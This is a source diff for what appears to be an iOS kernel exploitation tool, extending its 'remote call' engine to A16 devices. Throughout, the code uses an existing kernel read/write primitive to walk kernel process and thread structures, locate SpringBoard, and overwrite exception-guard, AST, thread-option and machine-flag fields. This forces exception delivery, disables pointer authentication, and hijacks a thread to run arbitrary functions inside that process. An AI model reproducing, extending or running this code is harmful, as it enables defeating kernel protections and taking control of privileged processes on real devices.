@@ -27,6 +27,7 @@ static const uint64_t kDuoUserVAMask = 0x7fffffffffULL;
 enum {
     RCASTGuard = 0x1000,
     RCOSReasonGuard = 23,
+    RCExceptionGuardType = 12,
     RCThreadInMachException = 0x8000,
     RCArmMachineThreadDisableUserJOP = 0x1,
     RCArmThreadState64NoPtrauth = 0x1,
@@ -470,13 +471,30 @@ static BOOL RCQuiesceTransport(uint32_t timeoutMs, krw_log_block_t logger,
     return YES;
 }
 
+static BOOL RCLayoutIsA16_39Bit(void) {
+    return KRWDuoRemoteCallIsA16_39Bit() != 0;
+}
+
 static uint64_t RCCanonicalize(uint64_t value) {
+    if (RCLayoutIsA16_39Bit()) {
+        // A16/H15G 39-bit kernel VA: data-PAC tags live above bit 38.
+        uint64_t low = value & UINT64_C(0x0000007FFFFFFFFF);
+        if (low & UINT64_C(0x0000004000000000)) {
+            low |= ~UINT64_C(0x0000007FFFFFFFFF);
+        }
+        return low;
+    }
     value &= kDuoVAMask;
     if (value & kDuoVASign) value |= ~kDuoVAMask;
     return value;
 }
 
 static BOOL RCIsKernelPointer(uint64_t value) {
+    if (RCLayoutIsA16_39Bit()) {
+        return value != 0 &&
+            (value & UINT64_C(0xFFFFFF8000000000)) ==
+                UINT64_C(0xFFFFFF8000000000);
+    }
     uint64_t normalized = value | kDuoTagMask;
     return value != 0 &&
         (normalized & 0xfffffc0000000000ULL) == 0xfffffc0000000000ULL &&
@@ -484,12 +502,25 @@ static BOOL RCIsKernelPointer(uint64_t value) {
 }
 
 static uint64_t RCPointerForAccess(uint64_t raw) {
+    if (RCLayoutIsA16_39Bit()) return RCCanonicalize(raw);
     if (RCIsKernelPointer(raw)) return raw;
     uint64_t canonical = RCCanonicalize(raw);
     return (canonical & ~kDuoTagMask) | (raw & kDuoTagMask);
 }
 
 static uint64_t RCDecodeSMRPointer(uint64_t raw) {
+    if (RCLayoutIsA16_39Bit()) {
+        // A16/H15G 39-bit SMR pointer reconstruction: tag bits 2 << 37.
+        uint64_t value = raw & UINT64_C(0x0000007FFFFFFFFF);
+        if ((value & UINT64_C(0x0000004000000000)) == 0) {
+            if (!value) return 0;
+            value = (value & UINT64_C(0x0000007FFFFFC000)) |
+                UINT64_C(0x0000004000000000);
+        } else {
+            value &= UINT64_C(0x0000007FFFFFFFE0);
+        }
+        return RCCanonicalize(value);
+    }
     uint64_t value = raw & kDuoVAMask;
     if ((value & kDuoVASign) == 0) {
         if (!value) return 0;
@@ -539,7 +570,9 @@ static BOOL RCResolveProcByPID(pid_t wanted, uint64_t slide,
         cachedSlide = slide;
     }
 
-    unsigned shift = (unsigned)((descriptor >> 48) & 0x3f);
+    BOOL a16Layout = o->a16_39bit != 0;
+    unsigned shift = (unsigned)((descriptor >> 48) &
+        (a16Layout ? 0xff : 0x3f));
     if (shift < 32 || shift > 63) {
         if (error) *error = RCError(21, @"invalid PID hash shift");
         return NO;
@@ -549,7 +582,10 @@ static BOOL RCResolveProcByPID(pid_t wanted, uint64_t slide,
         if (error) *error = RCError(22, @"invalid PID hash mask");
         return NO;
     }
-    uint64_t table = descriptor | UINT64_C(0x00ff000000000000);
+    uint64_t table = a16Layout ?
+        ((descriptor & UINT64_C(0x0000FFFFFFFFFFFF)) |
+         UINT64_C(0xFFFF000000000000)) :
+        (descriptor | UINT64_C(0x00ff000000000000));
     uint64_t index = RCPIDHash((uint32_t)wanted) & (uint32_t)mask;
     if (!RCIsKernelPointer(table) || index + 5 > mask) {
         if (error) *error = RCError(23, @"unsafe PID hash bucket");
@@ -578,6 +614,65 @@ static BOOL RCResolveProcByPID(pid_t wanted, uint64_t slide,
     return NO;
 }
 
+static BOOL RCResolveTaskForProc(uint64_t proc, uint64_t *taskOut,
+                                 uint64_t *procROOut,
+                                 NSError **error, NSString *label) {
+    const KRWDuoRemoteCallOffsets *o = &kKRWDuoRemoteCallOffsetsCurrent;
+    uint64_t task = 0, procRO = 0;
+    if (o->a16_39bit) {
+        if (!RCReadPointer(proc + o->proc_ro, &procRO, error,
+                           [label stringByAppendingString:@" proc_ro"])) {
+            return NO;
+        }
+        if (!RCReadPointer(procRO + o->proc_ro_task, &task, error,
+                           [label stringByAppendingString:@" proc_ro.task"])) {
+            return NO;
+        }
+    } else {
+        // arm64e.x1 embeds struct task in struct proc at proc+proc_task.
+        task = proc + o->proc_task;
+    }
+    if (!RCIsKernelPointer(task)) {
+        if (error && !*error) {
+            *error = RCError(25, [NSString stringWithFormat:
+                @"%@ resolved invalid task 0x%016llx", label, task]);
+        }
+        return NO;
+    }
+    if (taskOut) *taskOut = task;
+    if (procROOut) *procROOut = procRO;
+    return YES;
+}
+
+static int RCProcCommMatchesA16(uint64_t proc, const char *wanted,
+                                NSError **error, NSString *label) {
+    const KRWDuoRemoteCallOffsets *o = &kKRWDuoRemoteCallOffsetsCurrent;
+    if (!wanted || !*wanted) return 0;
+    size_t wantedLength = strlen(wanted);
+    if (wantedLength > 31) return 0;
+    size_t offset = o->proc_name & 0xfU;
+    size_t firstAvailable = 16 - offset;
+    uint64_t window = proc + (o->proc_name & ~0xfULL);
+    uint8_t first[16] = {0};
+    if (!RCRead(window, first, sizeof(first), error, label)) return -1;
+    size_t check = wantedLength < firstAvailable ?
+        wantedLength : firstAvailable;
+    if (memcmp(first + offset, wanted, check) != 0) return 0;
+    if (wantedLength <= firstAvailable) {
+        if (wantedLength < firstAvailable) {
+            return first[offset + wantedLength] == '\0' ? 1 : 0;
+        }
+        return 1;
+    }
+    uint8_t second[16] = {0};
+    if (!RCRead(window + 16, second, sizeof(second), error, label)) return -1;
+    size_t rest = wantedLength - firstAvailable;
+    if (rest > sizeof(second)) return 0;
+    if (memcmp(second, wanted + firstAvailable, rest) != 0) return 0;
+    if (rest < sizeof(second)) return second[rest] == '\0' ? 1 : 0;
+    return 1;
+}
+
 static BOOL RCResolveProcByName(const char *wanted, uint64_t slide,
                                 uint64_t *procOut, pid_t *pidOut,
                                 NSError **error) {
@@ -589,20 +684,29 @@ static BOOL RCResolveProcByName(const char *wanted, uint64_t slide,
     uint64_t proc = RCPointerForAccess(raw);
     for (unsigned index = 0; index < 4096 && RCIsKernelPointer(proc);
          ++index) {
-        char name[17] = {0};
-        uint32_t pid = 0;
-        if (!RCRead(proc + o->proc_name, name, sizeof(name) - 1, error,
-                    @"proc.p_comm") ||
-            !RCRead32(proc + o->proc_pid, &pid, error, @"proc.p_pid")) {
-            return NO;
+        BOOL nameMatch = NO;
+        if (o->a16_39bit) {
+            int match = RCProcCommMatchesA16(proc, wanted, error,
+                                             @"proc.p_comm prefix");
+            if (match < 0) return NO;
+            nameMatch = match == 1;
+        } else {
+            char name[17] = {0};
+            if (!RCRead(proc + o->proc_name, name, sizeof(name) - 1, error,
+                        @"proc.p_comm")) return NO;
+            nameMatch = strncmp(name, wanted, sizeof(name) - 1) == 0;
         }
-        if (strncmp(name, wanted, sizeof(name) - 1) == 0) {
+        if (nameMatch) {
+            uint32_t pid = 0;
+            if (!RCRead32(proc + o->proc_pid, &pid, error, @"proc.p_pid")) {
+                return NO;
+            }
             *procOut = proc;
             if (pidOut) *pidOut = (pid_t)pid;
             return YES;
         }
         if (!RCRead64(proc + o->proc_list_next, &raw, error,
-                      @"proc.p_list.le_next")) return NO;
+                      @"proc.p.list.le_next")) return NO;
         if (!raw) break;
         uint64_t next = RCPointerForAccess(raw);
         if (next == proc) break;
@@ -710,6 +814,11 @@ static BOOL RCReadSavedStateSparse(uint64_t kernelThread,
                                    RCDuoSavedStateTail *tail,
                                    NSError **error, NSString *label) {
     const KRWDuoRemoteCallOffsets *o = &kKRWDuoRemoteCallOffsetsCurrent;
+    if (o->a16_39bit) {
+        if (error) *error = RCError(94,
+            @"x1 sparse saved-state layout is not valid on A16");
+        return NO;
+    }
     uint64_t address = 0;
     if (!RCReadPointer(kernelThread + o->thread_machine_user_state,
                        &address, error,
@@ -739,6 +848,14 @@ static BOOL RCExceptionIsInjectedGuard(const RCDuoExceptionMessage *message,
     return observed == guardCode ||
         ((observed >> 61) == GUARD_TYPE_MACH_PORT &&
          (observed & UINT64_C(0xffffffff)) == UINT64_C(0xf503));
+}
+
+static BOOL RCExceptionIsReturnTrap(const RCDuoExceptionMessage *message) {
+    if (!message || message->exception != EXC_BAD_ACCESS) return NO;
+    if (message->codeCount >= 2 &&
+        message->code[1] == UINT64_C(0x401)) return YES;
+    return (message->state.pc & UINT64_C(0xFFFFFFFFFF)) ==
+        UINT64_C(0x401);
 }
 
 __attribute__((naked, noinline))
@@ -908,6 +1025,33 @@ static BOOL RCPrepareCrossProcessExceptionReply(
         if (error) *error = RCError(109,
             @"target was already handling a Mach exception before arming");
         return NO;
+    }
+    if (o->a16_39bit) {
+        // A16/H15G: exact-zero the options qword, then restore the low options
+        // with a nonzero high lane (max carrier ordering).  The target is
+        // parked in exception delivery, so the transient scheduling bits in
+        // the qword are disposable, matching the validated A16 flow.
+        uint16_t desiredOptions =
+            (uint16_t)((uint32_t)originalOptions & 0xffffU) &
+            (uint16_t)~RCThreadInMachException;
+        uint64_t desired =
+            (UINT64_C(1) << 32) | (uint64_t)desiredOptions;
+        if (!RCWrite64(kernelThread + o->thread_options, 0, error,
+                       [phase stringByAppendingString:
+                           @" TH_IN_MACH_EXCEPTION zero"]) ||
+            !RCWriteMonotonicMax64(kernelThread + o->thread_options,
+                                   desired, error,
+                                   [phase stringByAppendingString:
+                                       @" TH_IN_MACH_EXCEPTION restore"]) ||
+            !RCQuiesceTransport(180000, logger, error,
+                                [@"state-reply-" stringByAppendingString:
+                                    phase])) {
+            return NO;
+        }
+        RCLog(logger,
+            @"RC DUO STATE_REPLY phase=%@ policy=a16-zero-max-options options=0x%016llx",
+            phase, desired);
+        return YES;
     }
     if (!RCWrite64(kernelThread + o->thread_options, originalOptions,
                    error, [phase stringByAppendingString:
@@ -1561,6 +1705,11 @@ static BOOL RCPreparePACSigner(uint64_t selfTask,
                                uint64_t ropKey, uint64_t jopKey,
                                RCDuoPACSigner *signer, NSError **error) {
     const KRWDuoRemoteCallOffsets *o = &kKRWDuoRemoteCallOffsetsCurrent;
+    if (o->a16_39bit) {
+        if (error) *error = RCError(34,
+            @"x1 PAC signer must not run on the A16 no-ptrauth target layout");
+        return NO;
+    }
     RCInitializePACSigner(signer);
     if (![NSProcessInfo.processInfo.arguments
             containsObject:@"--rc-pac-signer-suspended-legacy"])
@@ -1773,6 +1922,11 @@ static BOOL RCPrepareCooperativePACSigner(uint64_t selfTask,
                                           RCDuoPACSigner *signer,
                                           NSError **error) {
     const KRWDuoRemoteCallOffsets *o = &kKRWDuoRemoteCallOffsetsCurrent;
+    if (o->a16_39bit) {
+        if (error) *error = RCError(87,
+            @"x1 cooperative PAC signer must not run on the A16 layout");
+        return NO;
+    }
     if ((ropKey | jopKey) == 0) {
         if (error) *error = RCError(56, @"target PAC keys were both zero");
         return NO;
@@ -2014,13 +2168,14 @@ static BOOL RCDuoRemoteDispatch(
     }
     RCDuoThreadState state = pending->state;
     uint64_t signedPC = 0, signedLR = 0;
-    BOOL noPtrauth =
+    BOOL a16Layout = RCLayoutIsA16_39Bit();
+    BOOL noPtrauth = a16Layout ||
         (state.flags & RCArmThreadState64NoPtrauth) != 0;
     if (noPtrauth) {
-        /* The exact x1 kernel's machine-thread flag makes the state converter
-         * copy these canonical values without cross-task PAC authentication.
-         * The callee's own PACIBSP/RETAB pair signs and authenticates the raw
-         * 0x401 LR normally. */
+        /* The exact target kernel's machine-thread flag makes the state
+         * converter copy these canonical values without cross-task PAC
+         * authentication. On A16 the validated flow also clears the state
+         * flags word on exception replies. */
         signedPC = targetFunction;
         signedLR = UINT64_C(0x401);
     } else {
@@ -2033,9 +2188,13 @@ static BOOL RCDuoRemoteDispatch(
             return NO;
         }
     }
-    state.flags &= ~(RCArmThreadState64IBSignedLR |
-                     RCArmThreadState64KernelSignedPC |
-                     RCArmThreadState64KernelSignedLR);
+    if (a16Layout) {
+        state.flags = 0;
+    } else {
+        state.flags &= ~(RCArmThreadState64IBSignedLR |
+                         RCArmThreadState64KernelSignedPC |
+                         RCArmThreadState64KernelSignedLR);
+    }
     state.pc = signedPC;
     state.lr = signedLR;
     memset(state.x, 0, 8 * sizeof(state.x[0]));
@@ -2056,8 +2215,7 @@ static BOOL RCDuoRemoteDispatch(
                          error, label)) return NO;
     *pending = next;
     *pendingActive = YES;
-    BOOL valid = next.exception == EXC_BAD_ACCESS && next.codeCount >= 2 &&
-        next.code[1] == UINT64_C(0x401);
+    BOOL valid = RCExceptionIsReturnTrap(&next);
     RCLog(logger,
         @"RC DUO CALL call=%@ mode=%@ function=0x%016llx return=0x%016llx exception=%u code1=0x%016llx valid=%d",
         label, noPtrauth ? @"no-ptrauth" : @"signed",
@@ -2444,8 +2602,17 @@ static BOOL RCDuoEnableNoPtrauthThreadState(
     uint64_t targetThread, uint64_t originalMachineFlagsWord,
     krw_log_block_t logger, NSError **error) {
     const KRWDuoRemoteCallOffsets *o = &kKRWDuoRemoteCallOffsetsCurrent;
-    uint64_t desired = originalMachineFlagsWord |
-        (uint64_t)RCArmMachineThreadDisableUserJOP;
+    uint64_t desired;
+    if (o->a16_39bit) {
+        // H15G max-write ordering needs a nonzero high lane; the upper dword
+        // at thread+0x104 is padding before machine.contextData and unread.
+        desired = (UINT64_C(1) << 32) |
+            (uint64_t)((uint32_t)originalMachineFlagsWord |
+                       (uint32_t)RCArmMachineThreadDisableUserJOP);
+    } else {
+        desired = originalMachineFlagsWord |
+            (uint64_t)RCArmMachineThreadDisableUserJOP;
+    }
     BOOL alreadyEnabled = desired == originalMachineFlagsWord;
     if (!alreadyEnabled &&
         !RCWrite64(targetThread + o->thread_machine_flags, desired, error,
@@ -2479,7 +2646,10 @@ static BOOL RCRunDuoRemoteCall(const RCDuoAnimSpeedOptions *animOptions,
     }
     // An arm64 slice can execute PACIA as a no-op on this device. Reject it
     // before touching the target, even if a future carrier clears the gate.
-    if (!krw_duo_pac_self_test(NULL, error)) return NO;
+    // A16/H15G uses the no-ptrauth target state mode and never invokes the x1
+    // PAC signer helper, so the x1 self-test is not applicable there.
+    if (!KRWDuoRemoteCallIsA16_39Bit() &&
+        !krw_duo_pac_self_test(NULL, error)) return NO;
     if (!krw_is_ready()) {
         if (error) *error = RCError(2, @"KRW is not initialized");
         return NO;
@@ -2504,12 +2674,14 @@ static BOOL RCRunDuoRemoteCall(const RCDuoAnimSpeedOptions *animOptions,
     }
 
     const KRWDuoRemoteCallOffsets *o = &kKRWDuoRemoteCallOffsetsCurrent;
+    BOOL a16Layout = o->a16_39bit != 0;
     NSError *operationError = nil;
     mach_port_t selfThreadMach = MACH_PORT_NULL;
     mach_port_t dummyThreadMach = MACH_PORT_NULL;
     mach_port_t exceptionPort = MACH_PORT_NULL;
-    uint64_t selfProc = 0, selfTask = 0, selfThread = 0;
+    uint64_t selfProc = 0, selfTask = 0, selfThread = 0, selfProcRO = 0;
     uint64_t targetProc = 0, targetTask = 0, targetThread = 0, targetTro = 0;
+    uint64_t targetProcRO = 0, targetCpuData = 0;
     uint64_t targetListHead = 0;
     uint32_t targetCtid = 0;
     NSArray<NSString *> *processArguments =
@@ -2534,13 +2706,14 @@ static BOOL RCRunDuoRemoteCall(const RCDuoAnimSpeedOptions *animOptions,
     uint64_t originalActionsPointer = 0;
     uint64_t originalGuardWord = 0;
     uint64_t originalMachInfo = 0, originalCode = 0, originalASTWord = 0;
+    uint64_t originalSubcode = 0, subcodeAddress = 0;
     uint64_t guardWordAddress = 0, deliverGuardWord = 0;
     uint64_t machInfoAddress = 0, codeAddress = 0, astWordAddress = 0;
     uint64_t guardCode = 0, machInfo = RCOSReasonGuard;
     uint64_t astBit = 0, astWord = 0;
     BOOL actionsMayBeInstalled = NO;
     BOOL dummyMutexSafe = YES;
-    BOOL guardPatched = NO, guardFieldsPatched = NO;
+    BOOL guardPatched = NO, guardFieldsPatched = NO, subcodePatched = NO;
     BOOL injectionPatched = NO;
     BOOL readSessionOpen = NO, postWakeRestored = NO;
     BOOL firstExceptionReceived = NO, firstExceptionReplied = NO;
@@ -2571,15 +2744,21 @@ static BOOL RCRunDuoRemoteCall(const RCDuoAnimSpeedOptions *animOptions,
                                     &operationError)) {
         goto cleanup;
     }
-    selfTask = selfProc + o->proc_task;
-    targetTask = targetProc + o->proc_task;
-    if (!RCRead32(selfTask + o->task_shared_region_slide,
-                  &selfSharedCacheSlide, &operationError,
-                  @"remote-call self shared-cache slide") ||
-        !RCRead32(targetTask + o->task_shared_region_slide,
-                  &targetSharedCacheSlide, &operationError,
-                  @"remote-call target shared-cache slide")) {
+    if (!RCResolveTaskForProc(selfProc, &selfTask, &selfProcRO,
+                              &operationError, @"self task") ||
+        !RCResolveTaskForProc(targetProc, &targetTask, &targetProcRO,
+                              &operationError, @"target task")) {
         goto cleanup;
+    }
+    if (!a16Layout) {
+        if (!RCRead32(selfTask + o->task_shared_region_slide,
+                      &selfSharedCacheSlide, &operationError,
+                      @"remote-call self shared-cache slide") ||
+            !RCRead32(targetTask + o->task_shared_region_slide,
+                      &targetSharedCacheSlide, &operationError,
+                      @"remote-call target shared-cache slide")) {
+            goto cleanup;
+        }
     }
     selfThreadMach = mach_thread_self();
     if (!MACH_PORT_VALID(selfThreadMach) ||
@@ -2608,9 +2787,12 @@ static BOOL RCRunDuoRemoteCall(const RCDuoAnimSpeedOptions *animOptions,
         uint64_t savedAddress = 0;
         RCDuoSavedStateHead savedHead = {0};
         RCDuoSavedStateTail savedTail = {0};
-        BOOL savedOK = RCReadSavedStateSparse(
-            threadCursor, &savedAddress, &savedHead, &savedTail,
-            NULL, @"thread list");
+        BOOL savedOK = NO;
+        if (!a16Layout) {
+            savedOK = RCReadSavedStateSparse(
+                threadCursor, &savedAddress, &savedHead, &savedTail,
+                NULL, @"thread list");
+        }
         if (RCRead32(threadCursor + o->thread_ctid, &ctid,
                      &operationError, @"thread list ctid") &&
             RCRead64(threadCursor + o->thread_options, &options,
@@ -2637,6 +2819,7 @@ static BOOL RCRunDuoRemoteCall(const RCDuoAnimSpeedOptions *animOptions,
             if (index == requestedThreadIndex) {
                 targetThread = threadCursor;
                 targetCtid = ctid;
+                targetCpuData = RCPointerForAccess(cpuData);
                 break;
             }
         } else {
@@ -2668,20 +2851,32 @@ static BOOL RCRunDuoRemoteCall(const RCDuoAnimSpeedOptions *animOptions,
         !RCRead64(targetTro + o->thread_ro_exc_actions,
                   &originalActionsPointer, &operationError,
                   @"thread_ro exception actions") ||
-        !RCRead64(targetThread + o->thread_rop_pid, &targetRopKey,
-                  &operationError, @"target ROP key") ||
-        !RCRead64(targetThread + o->thread_jop_pid, &targetJopKey,
-                  &operationError, @"target JOP key") ||
         !RCRead64(targetThread + o->thread_options, &targetOriginalOptions,
                   &operationError, @"target original thread options") ||
         !RCRead64(targetThread + o->thread_machine_flags,
                   &targetOriginalMachineFlagsWord, &operationError,
-                  @"target original machine flags") ||
-        troOwner != targetThread || troTask != targetTask ||
+                  @"target original machine flags")) {
+        goto cleanup;
+    }
+    if (!a16Layout) {
+        if (!RCRead64(targetThread + o->thread_rop_pid, &targetRopKey,
+                      &operationError, @"target ROP key") ||
+            !RCRead64(targetThread + o->thread_jop_pid, &targetJopKey,
+                      &operationError, @"target JOP key")) {
+            goto cleanup;
+        }
+    }
+    if (troOwner != targetThread || troTask != targetTask ||
         targetCtid == 0) {
         if (!operationError) operationError = RCError(41,
             @"target thread snapshot did not match");
         goto cleanup;
+    }
+    if (a16Layout && (!RCIsKernelPointer(targetCpuData) ||
+        (targetCpuData & 7) != 0)) {
+        // CPU data pointer is optional for delivery (the target thread AST
+        // still fires); clear it so the post-wake CPU kick is skipped.
+        targetCpuData = 0;
     }
     if (originalActionsPointer != 0 &&
         !(targetOriginalMachineFlagsWord &
@@ -2699,7 +2894,7 @@ static BOOL RCRunDuoRemoteCall(const RCDuoAnimSpeedOptions *animOptions,
             @"RC DUO HANDLER stale_action=0x%016llx provenance=no-ptrauth replacing=1",
             originalActionsPointer);
     }
-    if ((targetRopKey | targetJopKey) == 0) {
+    if (!a16Layout && (targetRopKey | targetJopKey) == 0) {
         operationError = RCError(60, @"target PAC keys were both zero");
         goto cleanup;
     }
@@ -2716,6 +2911,7 @@ static BOOL RCRunDuoRemoteCall(const RCDuoAnimSpeedOptions *animOptions,
     guardWordAddress = targetTask + (o->task_exc_guard & ~7U);
     machInfoAddress = targetThread + o->thread_mach_exc_os_reason;
     codeAddress = targetThread + o->thread_mach_exc_code;
+    subcodeAddress = targetThread + o->thread_mach_exc_subcode;
     astWordAddress = targetThread + (o->thread_ast & ~7U);
     if (!RCRead64(guardWordAddress, &originalGuardWord, &operationError,
                   @"task_exc_guard qword") ||
@@ -2725,20 +2921,37 @@ static BOOL RCRunDuoRemoteCall(const RCDuoAnimSpeedOptions *animOptions,
                   @"thread mach_exc code") ||
         !RCRead64(astWordAddress, &originalASTWord, &operationError,
                   @"thread AST qword")) goto cleanup;
+    if (a16Layout &&
+        !RCRead64(subcodeAddress, &originalSubcode, &operationError,
+                  @"thread mach_exc subcode")) goto cleanup;
     unsigned guardShift = (o->task_exc_guard & 7U) * 8U;
     uint32_t guard = (uint32_t)(originalGuardWord >> guardShift);
     if (guard & 0xffff0000U) {
         operationError = RCError(44, @"task_exc_guard high bits were nonzero");
         goto cleanup;
     }
-    uint32_t deliverGuard =
-        (guard & ~(TASK_EXC_GUARD_MP_CORPSE | TASK_EXC_GUARD_MP_FATAL)) |
-        TASK_EXC_GUARD_MP_DELIVER;
-    uint64_t guardMask = UINT64_C(0xffffffff) << guardShift;
-    deliverGuardWord = (originalGuardWord & ~guardMask) |
-        ((uint64_t)deliverGuard << guardShift);
-    guardCode = ((uint64_t)GUARD_TYPE_MACH_PORT << 61) |
-        ((uint64_t)kGUARD_EXC_INVALID_RIGHT << 32) | UINT64_C(0xf503);
+    if (a16Layout) {
+        // A16 flow adds MP_DELIVER monotonically; the non-fatal guard code
+        // below prevents a fatal delivery even if other flags are set.
+        deliverGuardWord = originalGuardWord;
+        if (!(guard & TASK_EXC_GUARD_MP_DELIVER)) {
+            deliverGuardWord |= (uint64_t)TASK_EXC_GUARD_MP_DELIVER <<
+                guardShift;
+        }
+        machInfo = ((uint64_t)RCExceptionGuardType << 32) |
+            (uint64_t)RCOSReasonGuard;
+        guardCode = ((uint64_t)GUARD_TYPE_MACH_PORT << 61) |
+            (UINT64_C(0x00100000) << 32) | UINT64_C(0x4141);
+    } else {
+        uint32_t deliverGuard =
+            (guard & ~(TASK_EXC_GUARD_MP_CORPSE | TASK_EXC_GUARD_MP_FATAL)) |
+            TASK_EXC_GUARD_MP_DELIVER;
+        uint64_t guardMask = UINT64_C(0xffffffff) << guardShift;
+        deliverGuardWord = (originalGuardWord & ~guardMask) |
+            ((uint64_t)deliverGuard << guardShift);
+        guardCode = ((uint64_t)GUARD_TYPE_MACH_PORT << 61) |
+            ((uint64_t)kGUARD_EXC_INVALID_RIGHT << 32) | UINT64_C(0xf503);
+    }
     unsigned astShift = (o->thread_ast & 7U) * 8U;
     astBit = (uint64_t)RCASTGuard << astShift;
     astWord = originalASTWord | astBit;
@@ -2749,7 +2962,7 @@ static BOOL RCRunDuoRemoteCall(const RCDuoAnimSpeedOptions *animOptions,
     }
     if (machInfo <= originalMachInfo || guardCode <= originalCode) {
         operationError = RCError(67,
-            @"guard exception fields were not monotonic on H18");
+            @"guard exception fields were not monotonic");
         goto cleanup;
     }
     RCLog(logger,
@@ -2813,28 +3026,45 @@ static BOOL RCRunDuoRemoteCall(const RCDuoAnimSpeedOptions *animOptions,
     }
     intptr_t getpidSlide = 0;
     if (!RCDyldSlideForAddress(getpidSymbol, &getpidSlide) ||
-        getpidSlide < 0 || (uint64_t)getpidSlide > UINT32_MAX ||
-        (uint32_t)getpidSlide != selfSharedCacheSlide) {
+        getpidSlide < 0 || (uint64_t)getpidSlide > UINT32_MAX) {
         operationError = RCError(45, [NSString stringWithFormat:
-            @"local shared-cache slide mismatch: dyld=0x%llx task=0x%x",
-            (uint64_t)getpidSlide, selfSharedCacheSlide]);
+            @"could not resolve local shared-cache slide: dyld=0x%llx",
+            (uint64_t)getpidSlide]);
         goto cleanup;
     }
-    if (!RCPreparePACSigner(selfTask, targetRopKey, targetJopKey,
-                            &pacSigner, &operationError)) {
-        goto cleanup;
+    if (a16Layout) {
+        // A16/H15G has no task_shared_region_slide offset pinned yet and the
+        // validated A16 RemoteCall path uses the same dyld shared-cache base
+        // in the app and SpringBoard.  Use the dyld slide on both sides.
+        selfSharedCacheSlide = (uint32_t)getpidSlide;
+        targetSharedCacheSlide = selfSharedCacheSlide;
+        pacSigner.localSharedCacheSlide = selfSharedCacheSlide;
+        pacSigner.targetSharedCacheSlide = targetSharedCacheSlide;
+    } else {
+        if ((uint32_t)getpidSlide != selfSharedCacheSlide) {
+            operationError = RCError(45, [NSString stringWithFormat:
+                @"local shared-cache slide mismatch: dyld=0x%llx task=0x%x",
+                (uint64_t)getpidSlide, selfSharedCacheSlide]);
+            goto cleanup;
+        }
+        if (!RCPreparePACSigner(selfTask, targetRopKey, targetJopKey,
+                                &pacSigner, &operationError)) {
+            goto cleanup;
+        }
+        pacSigner.localSharedCacheSlide = selfSharedCacheSlide;
+        pacSigner.targetSharedCacheSlide = targetSharedCacheSlide;
     }
-    pacSigner.localSharedCacheSlide = selfSharedCacheSlide;
-    pacSigner.targetSharedCacheSlide = targetSharedCacheSlide;
     uint64_t targetGetpid = 0;
     if (!RCDuoTranslateSharedCacheAddress(
             &pacSigner, (uint64_t)(uintptr_t)getpidSymbol, YES,
             &targetGetpid, &operationError, @"getpid")) goto cleanup;
     RCLog(logger,
-          @"RC DUO PAC prepared thread=0x%016llx cooperative=1 self_slide=0x%08x target_slide=0x%08x target_getpid=0x%016llx",
+          @"RC DUO %@ prepared thread=0x%016llx self_slide=0x%08x target_slide=0x%08x target_getpid=0x%016llx",
+          a16Layout ? @"A16 no-ptrauth" : @"PAC cooperative",
           pacSigner.kernelThread, selfSharedCacheSlide,
           targetSharedCacheSlide, targetGetpid);
-    if ([NSProcessInfo.processInfo.arguments
+    if (!a16Layout &&
+        [NSProcessInfo.processInfo.arguments
             containsObject:@"--rc-worker-getpid-preflight"]) {
         uint64_t signedPC = 0, signedLR = 0;
         if (!RCExecutePACSigner(&pacSigner,
@@ -2865,9 +3095,20 @@ static BOOL RCRunDuoRemoteCall(const RCDuoAnimSpeedOptions *animOptions,
     // intentionally an exact (potentially decreasing) update. Preserve the
     // neighboring task field and mutate SpringBoard only after the signer,
     // dummy thread, and exception port are all prepared.
-    guardPatched = YES;
-    if (!RCWrite64(guardWordAddress, deliverGuardWord, &operationError,
-                   @"task_exc_guard delivery")) goto cleanup;
+    if (a16Layout) {
+        if (deliverGuardWord != originalGuardWord) {
+            guardPatched = YES;
+            if (!RCWriteMonotonicMax64(guardWordAddress, deliverGuardWord,
+                                       &operationError,
+                                       @"task_exc_guard delivery")) {
+                goto cleanup;
+            }
+        }
+    } else {
+        guardPatched = YES;
+        if (!RCWrite64(guardWordAddress, deliverGuardWord, &operationError,
+                       @"task_exc_guard delivery")) goto cleanup;
+    }
     uint64_t guardReadback = 0;
     if (!RCRead64(guardWordAddress, &guardReadback, &operationError,
                   @"task_exc_guard delivery readback") ||
@@ -2905,6 +3146,11 @@ static BOOL RCRunDuoRemoteCall(const RCDuoAnimSpeedOptions *animOptions,
     RCLog(logger,
         @"RC DUO INJECT fields_ready=1 info=0x%016llx code=0x%016llx",
         armedMachInfo, armedCode);
+    if (a16Layout && originalSubcode != 0) {
+        if (!RCWrite64(subcodeAddress, 0, &operationError,
+                       @"thread mach_exc guard subcode zero")) goto cleanup;
+        subcodePatched = YES;
+    }
 
     if (!RCReadSessionEnd(&operationError,
                           @"remote-call discovery")) goto cleanup;
@@ -2923,6 +3169,8 @@ static BOOL RCRunDuoRemoteCall(const RCDuoAnimSpeedOptions *animOptions,
         .triggerValue = astWord,
         .restoreAddress = { machInfoAddress, codeAddress },
         .restoreValue = { originalMachInfo, originalCode },
+        .kickCpuData = a16Layout ? targetCpuData : 0,
+        .kickTargetThread = (a16Layout && targetCpuData) ? targetThread : 0,
     };
     if (!RCSetExceptionPortWithTRODance(
             selfTask, targetTask, targetThread,
@@ -2957,19 +3205,25 @@ static BOOL RCRunDuoRemoteCall(const RCDuoAnimSpeedOptions *animOptions,
     postWakeRestored = YES;
     guardFieldsPatched = NO;
     injectionPatched = NO;
+    if (subcodePatched) {
+        if (!RCWrite64(subcodeAddress, originalSubcode, &operationError,
+                       @"thread mach_exc subcode restore")) goto cleanup;
+        subcodePatched = NO;
+    }
     RCLog(logger,
         @"RC DUO TRAP exception=%u pc=0x%016llx lr=0x%016llx sp=0x%016llx flags=0x%x",
         firstException.exception, firstException.state.pc,
         firstException.state.lr, firstException.state.sp,
         firstException.state.flags);
-    if (!targetNoPtrauthEnabled ||
-        !(firstException.state.flags & RCArmThreadState64NoPtrauth) ||
-        !firstException.state.pc ||
-        firstException.state.pc > kDuoUserVAMask ||
-        !firstException.state.sp ||
-        firstException.state.sp > kDuoUserVAMask) {
+    BOOL firstStateCanonical = firstException.state.pc &&
+        firstException.state.pc <= kDuoUserVAMask &&
+        firstException.state.sp &&
+        firstException.state.sp <= kDuoUserVAMask;
+    if (!targetNoPtrauthEnabled || !firstStateCanonical ||
+        (!a16Layout &&
+         !(firstException.state.flags & RCArmThreadState64NoPtrauth))) {
         operationError = RCError(168, [NSString stringWithFormat:
-            @"target did not deliver canonical NO_PTRAUTH state: pc=0x%016llx sp=0x%016llx flags=0x%x",
+            @"target did not deliver canonical state: pc=0x%016llx sp=0x%016llx flags=0x%x",
             firstException.state.pc, firstException.state.sp,
